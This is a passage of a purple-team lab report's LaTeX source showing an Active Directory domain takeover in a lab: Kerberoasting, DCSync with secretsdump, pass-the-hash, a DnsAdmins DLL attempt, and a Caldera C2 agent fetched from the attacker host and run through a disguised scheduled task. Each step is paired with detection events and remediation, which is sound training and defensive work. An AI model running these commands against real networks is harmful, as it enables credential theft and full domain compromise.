+impacket-GetUserSPNs sevenkingdoms.local/rhetta.kettie:'<REDACTED-PASSWORD>' \
+  -dc-ip 192.168.122.50 -request -outputfile kerberoast.txt
+\end{lstlisting}
+
+\noindent\textbf{Result:} a TGS-REP for \texttt{svc\_backup} (SPN:
+\texttt{MSSQLSvc/dc01.sevenkingdoms.local:1433}).
+
+\begin{lstlisting}[language=bash]
+hashcat -m 13100 kerberoast.txt /usr/share/wordlists/rockyou.txt
+# svc_backup:<REDACTED>   (rockyou, < 1 second)
+\end{lstlisting}
+
+% (screenshots omitted in the public version)
+
+\begin{bluebox}
+\textbf{Event 4769} (TGS request) with \textbf{RC4} encryption (etype 0x17) for a service account =
+strong Kerberoasting signal. \textbf{Remediation:} long ($\geq$ 25 chars) random passwords for
+service accounts, use \emph{Group Managed Service Accounts} (gMSA) where possible, force AES only
+(\texttt{msDS-SupportedEncryptionTypes}).
+\end{bluebox}
+
+% ==================================================================
+\section{Phase 5b --- Dominance via DCSync}
+% ==================================================================
+\begin{objbox}
+An account holding replication rights (\texttt{GetChanges} + \texttt{GetChangesAll}) can ask the DC
+for the domain secrets, including the \texttt{administrator} and \texttt{krbtgt} hashes. This is the
+reference dominance technique.
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+DCSync & \textbf{\texttt{impacket-secretsdump}} $\checkmark$, \texttt{mimikatz lsadump::dcsync} (Windows), \texttt{nxc smb --ntds} \\
+Pass-the-Hash & \textbf{\texttt{nxc smb -H}} $\checkmark$, \texttt{impacket-psexec}, \texttt{impacket-wmiexec}, \texttt{impacket-smbexec}, \texttt{evil-winrm -H} \\
+Golden Ticket & \texttt{impacket-ticketer} (if krbtgt falls), \texttt{mimikatz kerberos::golden} \\
+\end{tabular}
+\end{toolsbox}
+
+\begin{decisionbox}
+Administrator hash obtained? $\rightarrow$ \textbf{Pass-the-Hash} = proof of dominance \\
+krbtgt hash obtained? $\rightarrow$ \textbf{Golden Ticket} possible (persistence) \\
+No DCSync rights? $\rightarrow$ look for a local admin on the DC (\texttt{impacket-psexec} $\rightarrow$ \texttt{mimikatz} $\rightarrow$ dump SAM/NTDS) \\
+Physical/RDP access to the DC? $\rightarrow$ \texttt{ntdsutil} or copy \texttt{NTDS.dit} + \texttt{SYSTEM} hive
+\end{decisionbox}
+
+The \texttt{svc\_backup} account holds the replication rights (\texttt{GetChanges} +
+\texttt{GetChangesAll}), making it a direct DCSync target:
+
+\begin{lstlisting}[language=bash]
+impacket-secretsdump sevenkingdoms.local/svc_backup:'<REDACTED>'@192.168.122.50 -just-dc
+\end{lstlisting}
+
+\noindent\textbf{Result:} full NTDS.DIT dump --- 100+ accounts with NTLM hashes and Kerberos keys.
+
+\begin{center}
+\begin{tabular}{ll}
+\toprule
+Account & NTLM hash \\
+\midrule
+administrator & \texttt{<REDACTED-ADMIN-NTLM-HASH>} \\
+krbtgt & \texttt{<REDACTED-KRBTGT-NTLM-HASH>} \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+% (screenshots omitted in the public version)
+
+\subsection{Final verification --- Pass-the-Hash}
+
+\begin{lstlisting}[language=bash]
+nxc smb 192.168.122.50 -u administrator -H <REDACTED-ADMIN-NTLM-HASH>
+# SMB  192.168.122.50  445  DC01  [+] sevenkingdoms.local\administrator (Pwn3d!)
+\end{lstlisting}
+
+\noindent \textbf{(Pwn3d!)} = full control of the domain. The hash does match the
+\texttt{<REDACTED-PASSWORD>} password set when building the lab, but it was obtained \textbf{solely
+through the attack} (Kerberoasting $\rightarrow$ DCSync), with no prior knowledge.
+
+% (screenshots omitted in the public version)
+
+\begin{bluebox}
+\textbf{Event 4662} (replication by a non-DC account) = strong signal. \textbf{Remediation:} audit
+who holds \texttt{GetChanges/GetChangesAll} --- \texttt{svc\_backup} has no reason to have them. If
+\texttt{krbtgt} fell: rotate it \textbf{twice}. Also watch for \textbf{Pass-the-Hash}: Event 4624
+with \texttt{LogonType=3} and the NTLM package.
+\end{bluebox}
+
+% ==================================================================
+\section{Problems encountered and solutions}
+\label{sec:probs}
+% ==================================================================
+This is the most instructive part: everything that broke, and why.
+
+\begin{enumerate}[leftmargin=1.3em]
+\item \textbf{KRB\_AP\_ERR\_SKEW.} The DC was drifting (\emph{Pacific Standard Time} on a UTC
+hardware clock $\rightarrow$ $\sim$8\,h gap). No \texttt{qemu-guest-agent}
+($\rightarrow$ \texttt{virsh domtime --sync} ineffective). \emph{Fix:} admin WinRM,
+\texttt{Set-TimeZone -Id UTC; Set-Date}.
+\item \textbf{\texttt{certipy} not found.} On Kali the binary is \texttt{certipy-ad}. Do not install
+\texttt{python3-certipy} (dpkg conflict).
+\item \textbf{Shadow Credentials fails.} Requires AD CS / PKINIT, absent from the lab. Fell back to
+password reset via the same \texttt{GenericAll}.
+\item \textbf{\texttt{impacket-reg} ACCESS\_DENIED.} \emph{winreg} requires admin; the DnsAdmins
+power goes through MS-DNSP, not the remote registry.
+\item \textbf{No MS-DNSP tool on Linux.} \texttt{ServerLevelPluginDll} needs \texttt{dnscmd}
+(Windows) $\rightarrow$ DCSync pivot.
+\item \textbf{msfvenom (snap): Permission denied in /tmp.} Snap confinement $\rightarrow$ write the
+DLL under \texttt{\textasciitilde/dnspwn}. The snap's PostgreSQL error is harmless.
+\item \textbf{nxc \texttt{group-mem} module removed.} Use \texttt{--groups "<Group>"}.
+\item \textbf{KDC\_ERR\_C\_PRINCIPAL\_UNKNOWN.} The \texttt{dian.dee dee} account (space in the
+\emph{sAMAccountName}) $\rightarrow$ clean up \texttt{users.txt}.
+\item \textbf{Empty rockyou spray on dalia.} ``weak'' $\neq$ ``in rockyou'': a default like
+\texttt{Changeme123!} is not in it, but appears in default-password lists. Vary the wordlists by
+target.
+\item \textbf{\texttt{runas /netonly} ineffective on ws01 (not joined).} Even after changing the DNS
+to the DC, \texttt{dir \textbackslash\textbackslash dc01\textbackslash NETLOGON} failed (``user name
+or password incorrect''). A non-joined machine does not correctly handle Kerberos authentication for
+domain resources. \emph{Fix:} use WinRM (\texttt{Invoke-Command}) or \texttt{net use IPC\$} with
+explicit credentials.
+\item \textbf{\texttt{net use IPC\$} $\neq$ RPC authentication.} The SMB session created by
+\texttt{net use} is not inherited by \texttt{dnscmd}, which uses RPC over TCP (port 135 + dynamic).
+\emph{Fix:} \texttt{Invoke-Command} over WinRM runs directly on the DC.
+\item \textbf{Windows Defender removes the DLL.} \texttt{smbclient ls} returned
+\texttt{NT\_STATUS\_NO\_SUCH\_FILE} after upload. Disabling Defender from ws01 over WinRM is blocked
+(``ScriptContainedMaliciousContent''). \emph{Fix:} disable Defender \emph{on the DC itself} via RDP
+(\texttt{Set-MpPreference}).
+\item \textbf{msfvenom DLL ignored by DNS Server 2022.} Same DLL on disk, Defender off, correct
+registry key, the DNS service starts without loading the payload. Server 2022 requires the
+\texttt{DnsPluginInitialize/Cleanup/Query} exports absent from an msfvenom DLL. No \texttt{mingw}
+available to compile a proper DLL.
+\item \textbf{nxc output retrieval fails when DNS is down.} All execution methods (wmiexec, smbexec,
+atexec) run the command but cannot retrieve the output (internal DNS resolution broken). \emph{Fix:}
+\texttt{impacket-reg} and \texttt{impacket-services} (no output file to retrieve).
+\end{enumerate}
+
+% ==================================================================
+\section{Purple synthesis}
+% ==================================================================
+\renewcommand{\arraystretch}{1.25}
+\noindent\begin{tabularx}{\linewidth}{@{}>{\raggedright\arraybackslash}p{3.8cm}>{\raggedright\arraybackslash}p{3.8cm}X@{}}
+\arrayrulecolor{brand!25}\toprule
+\textbf{Technique} & \textbf{Detection (Event)} & \textbf{Remediation} \\
+\midrule
+AS-REP Roasting & 4768 without pre-auth & remove DONT\_REQ\_PREAUTH \\
+ACL abuse (reset, addmem) & 4728 / 4732 / 5136 & remove GenericAll ACEs \\
+DnsAdmins $\rightarrow$ DLL & 7040/7036 + registry key & empty DnsAdmins, watch the DNS plugin \\
+Kerberoasting & 4769 RC4 (etype 0x17) & gMSA, passwords $\geq$ 25 chars, AES only \\
+DCSync & 4662 (non-DC account) & audit GetChanges*, rotate krbtgt x2 \\
+Pass-the-Hash & 4624 LogonType=3 NTLM & disable NTLM, tier model, LAPS \\
+\bottomrule
+\end{tabularx}
+\renewcommand{\arraystretch}{1.0}
+
+% ==================================================================
+\section{Final kill chain}
+% ==================================================================
+\begin{tcolorbox}[colback=brand!5,colframe=brand!55,boxrule=0.6pt,left=8pt,right=8pt,top=5pt,bottom=5pt]
+\small\raggedright\sloppy
+\texttt{LDAP anon} $\to$ \texttt{AS-REP Roasting} (3 accounts) $\to$ \texttt{adpath graph} $\to$
+\texttt{ACL abuse} (GenericAll $\to$ ForceChangePassword $\to$ AddMember) $\to$
+\texttt{DnsAdmins} (blocked Server 2022) $\to$ \textit{pivot} \texttt{Kerberoasting} $\to$
+\texttt{svc\_backup} $\to$ \texttt{DCSync} $\to$ \texttt{NTDS.DIT} $\to$
+\texttt{PtH Administrator} $\to$ \textbf{domain compromised}
+\end{tcolorbox}
+
+\noindent\textbf{5 accounts gained through the attack:}
+\begin{center}
+\begin{tabular}{lll}
+\toprule
+Account & Password & Obtained via \\
+\midrule
+celesta.raf & \texttt{<REDACTED>} & AS-REP Roasting \\
+giselle.shauna & \texttt{<REDACTED>} & AS-REP Roasting \\
+guinevere.constancy & \texttt{<REDACTED>} & AS-REP Roasting \\
+rhetta.kettie & \texttt{<REDACTED-PASSWORD>} & reset (GenericAll) \\
+svc\_backup & \texttt{<REDACTED>} & Kerberoasting \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+% ==================================================================
+\section{Phase 6 --- C2 emulation with MITRE Caldera}
+% ==================================================================
+\begin{objbox}
+Replay the kill chain no longer by hand from Kali, but through a \textbf{C2 framework}
+(Command \& Control). An agent is dropped on the target and \emph{calls back} to the server at
+regular intervals to receive commands. This is the modus operandi of real attackers (Cobalt Strike,
+Sliver, Havoc); reproducing it in the lab helps understand C2 from the \textbf{red} side (automate)
+\emph{and} the \textbf{blue} side (what traces it leaves).
+\end{objbox}
+
+\begin{toolsbox}
+\begin{tabular}{@{}p{2.6cm}p{9.4cm}@{}}
+C2 framework & \textbf{\texttt{MITRE Caldera}} $\checkmark$, \texttt{Sliver}, \texttt{Havoc}, \texttt{Mythic}, \texttt{Cobalt Strike} (commercial) \\
+Agent & \textbf{\texttt{Sandcat}} (Go, cross-platform) $\checkmark$, \texttt{Manx} (reverse shell), \texttt{Ragdoll} (Python) \\
+Transport & \textbf{HTTP} $\checkmark$ (outbound callback, firewall bypass), DNS, TCP, WebSocket \\
+Action store & \textbf{\texttt{stockpile}} + \texttt{atomic} (2164 ATT\&CK abilities) $\checkmark$ \\
+\end{tabular}
+\end{toolsbox}
+
+\subsection{Architecture and scenario}
+Four objects chain together: \textbf{Agent} (the target) $\rightarrow$ \textbf{Ability} (one
+ATT\&CK-mapped action) $\rightarrow$ \textbf{Adversary} (a plan = ordered list of abilities)
+$\rightarrow$ \textbf{Operation} (running the plan against a group of agents).
+
+To stay realistic, the agent was \textbf{not} dropped as an administrator but as the first
+low-privilege account of the chain, \texttt{celesta.raf}, on a \textbf{workstation}
+(\texttt{WS01}, domain-joined Windows Server 2022). This simulates a real compromised employee
+machine, from which we must escalate to Domain Admin.
+
+\begin{lstlisting}[language=bash]
+# Caldera server on Kali (attacker host)
+cd caldera && source .venv/bin/activate && python3 server.py --insecure
+# -> http://localhost:8888  (red/admin)
+
+# Sandcat agent downloaded from Caldera (HTTP headers: file + platform)
+$h=@{"file"="sandcat.go";"platform"="windows"}
+Invoke-WebRequest http://192.168.122.1:8888/file/download -Method Post -Headers $h `
+  -OutFile C:\Users\Public\sandcat.exe
+
+# Run as celesta.raf (scheduled task -> Priv: User, true low-priv)
+schtasks /create /tn WinUpdate /tr "C:\Users\Public\sandcat.exe -server http://192.168.122.1:8888 -group lowpriv" \
+  /ru sevenkingdoms\celesta.raf /rp <REDACTED> /rl LIMITED /sc once /st 00:00 /f
+schtasks /run /tn WinUpdate
+\end{lstlisting}
+
+\subsection{Custom adversary and operation}
+Two profiles were created via the REST API: a ``native recon'' profile (built-in cmd tools) and a
+``PowerView/Get-AD recon'' profile. The operation launched from the \texttt{celesta.raf} foothold
+automatically ran the domain enumeration.
+
+\begin{center}
+\begin{tabular}{lll}
+\toprule
+Ability (ATT\&CK) & Technique & Result from WS01 \\
+\midrule
+Current User & T1033 & \texttt{sevenkingdoms\textbackslash celesta.raf} \\
+Find Domain & T1016 & SEVENKINGDOMS, WS01 = 192.168.122.112 \\
+Discover DC & T1018 & DC01 @ 192.168.122.50 \\
+Domain Account Disc. & T1087.002 & \texttt{net user /domain} (queries DC01) \\
+Enumerate Dom. Admins & T1069.002 & \textbf{Domain Admins = Administrator} \\
+Password Policy & T1201 & \textbf{Lockout: Never}, min 4 chars \\
+Extract SPNs (setspn) & T1558.003 & SPN \texttt{svc\_backup} / MSSQLSvc \\
+\bottomrule
+\end{tabular}
+\end{center}
+
+\begin{decisionbox}
+\texttt{Get-ADxxx} abilities (PowerView) stuck \texttt{PENDING} on WS01? $\rightarrow$ this is normal:
+a \textbf{workstation lacks the DC's RSAT AD module}. Fall back to \textbf{native} tools
+(\texttt{net}, \texttt{nltest}, \texttt{setspn}), which work everywhere. \\
+Missing external payload (PowerView, Rubeus, Mimikatz)? $\rightarrow$ register it as a Caldera
+\emph{payload} before running the ability, or create a custom native-tool ability. \\
+Agent \texttt{Elevated} vs \texttt{User}? $\rightarrow$ on the DC the agent inherits SYSTEM; on WS01
+via a \texttt{/rl LIMITED} scheduled task we get the account's true \texttt{User} level.
+\end{decisionbox}
+
+\subsection{Technical prerequisites encountered}
+Standing up this scenario required repairing and configuring the environment --- an instructive part:
+\begin{enumerate}[leftmargin=1.3em]
+\item \textbf{DC DNS broken by the DnsAdmins exploit.} The DNS service kept trying to load
+\texttt{\textbackslash\textbackslash192.168.122.1\textbackslash share\textbackslash evil.dll} and
+stopped immediately. The offending value was not under
+\texttt{...\textbackslash DNS\textbackslash Parameters} but under
+\texttt{...\textbackslash DNS\textbackslash \textbf{InternalParameters}\textbackslash ServerLevelPluginDll}.
+Deleting this key $\rightarrow$ healthy DNS, domain resolution restored (essential for the WS01 domain join).
+\item \textbf{Joining WS01 without a Domain Admin.} Done with \texttt{celesta.raf} alone: by default
+any domain user can join up to 10 machines (\texttt{ms-DS-MachineAccountQuota}).
+\item \textbf{Defender blocked \texttt{sandcat.exe}} (error \texttt{0x800700E1}, VIRUS\_INFECTED).
+Unlike the lab DC (where Defender is disabled), WS01 had Defender active, Tamper Protection included
+--- it had to be disabled from the graphical console before deploying the agent.
+\end{enumerate}
+
+\begin{bluebox}
+A C2 agent leaves exploitable traces: \textbf{regular HTTP callbacks} to the same IP (beaconing,
+detectable via \emph{jitter} despite randomization), \texttt{sandcat.exe} on disk, a suspicious
+\textbf{scheduled task} (Event 4698), an abnormal child process. \textbf{Remediation:} EDR (an active
+Defender would have stopped the agent --- which it did), outbound filtering/proxy, scheduled-task
+creation monitoring, and the mental rule: ``if Defender blocked me in the lab, it blocks the attacker
+in prod''.
+\end{bluebox}
+
+% ==================================================================
+\section{Remediation roadmap}
+% ==================================================================
+Actions ranked by priority. \textbf{P1} = closes the critical path (fix immediately),
+\textbf{P2} = greatly reduces the surface, \textbf{P3} = baseline hardening.
+
+\vspace{4pt}
+\renewcommand{\arraystretch}{1.3}
+\noindent\begin{tabularx}{\linewidth}{@{}p{1.1cm}X>{\raggedright\arraybackslash}p{2.6cm}@{}}
+\arrayrulecolor{brand!25}\toprule
+\textbf{Prio.} & \textbf{Action} & \textbf{Effort} \\
+\midrule
+\rowcolor{brandlt}\badge{sevcrit}{P1} & Remove the replication rights (\texttt{GetChanges}/\texttt{GetChangesAll}) from \texttt{svc\_backup}; move service accounts to \textbf{gMSA} (managed password, 120+ chars) & Medium \\
+\badge{sevcrit}{P1} & Audit and remove excessive \texttt{GenericAll}/\texttt{WriteDacl} ACEs; empty and monitor groups nested in \texttt{DnsAdmins} & Medium \\
+\rowcolor{brandlt}\badge{sevhigh}{P2} & Remove the \texttt{DONT\_REQ\_PREAUTH} flag from all accounts; force AES only & Low \\
+\badge{sevhigh}{P2} & Harden the password policy: length $\geq$ 14, complexity, \textbf{lockout} after N failures & Low \\
+\rowcolor{brandlt}\badge{sevmed}{P3} & Disable anonymous LDAP bind (\texttt{RestrictAnonymous}, remove \texttt{ANONYMOUS LOGON}) & Low \\
+\badge{sevmed}{P3} & Centralize logs and alert on Events 4768/4769 (RC4), 4662, 4728/4732, 4698 & Medium \\
+\bottomrule
+\end{tabularx}
+\renewcommand{\arraystretch}{1.0}
+
+\vspace{6pt}
+\noindent\textbf{Rationale:} closing a single P1 link (the service account or the ACL path) is enough
+to break the critical path to Domain Admin. The P2/P3 items reduce the surface and improve detection.
+
+% ==================================================================
+\section{Conclusion and lessons}
+% ==================================================================
+\begin{itemize}[leftmargin=1.3em]
+\item The domain is taken \textbf{without ever using} knowledge of how the lab was built:
+enumeration + public wordlists are enough --- this is what makes the exercise realistic.
+\item \textbf{Thinking in graphs} (adpath / BloodHound) turns a list of ACLs into a decidable path;
+this is the heart of modern lateral movement.
+\item Not every technique is ``Linux-native'': DnsAdmins is a genuine escalation, but completing it
+assumes Windows tooling \emph{and} a compatible OS. Server 2022 rendered the msfvenom DLL attack
+ineffective.
+\item Knowing how to \textbf{pivot} is a skill of its own: when DnsAdmins fails, Kerberoasting offers
+an alternative path to DCSync and full dominance.
+\item A \textbf{single} misconfigured service account (SPN + weak password + DCSync rights) is enough
+to compromise the entire domain.
+\item Every attack has its \textbf{defensive counterpart}: it is this measured attack \emph{and}
+defense story that makes a purple-team profile valuable.
+\item \textbf{Automating via a C2} (Caldera) shifts the perspective: the same kill chain becomes a
+replayable, ATT\&CK-mapped \emph{plan}, but it also reveals the reality of the field --- a real
+workstation (Defender on, no RSAT module) resists where a lab DC gives in. The difficulty is not the
+tool, but the \textbf{prerequisites}: DNS, firewall, EDR, account rights.
+\end{itemize}
+
+\end{document}
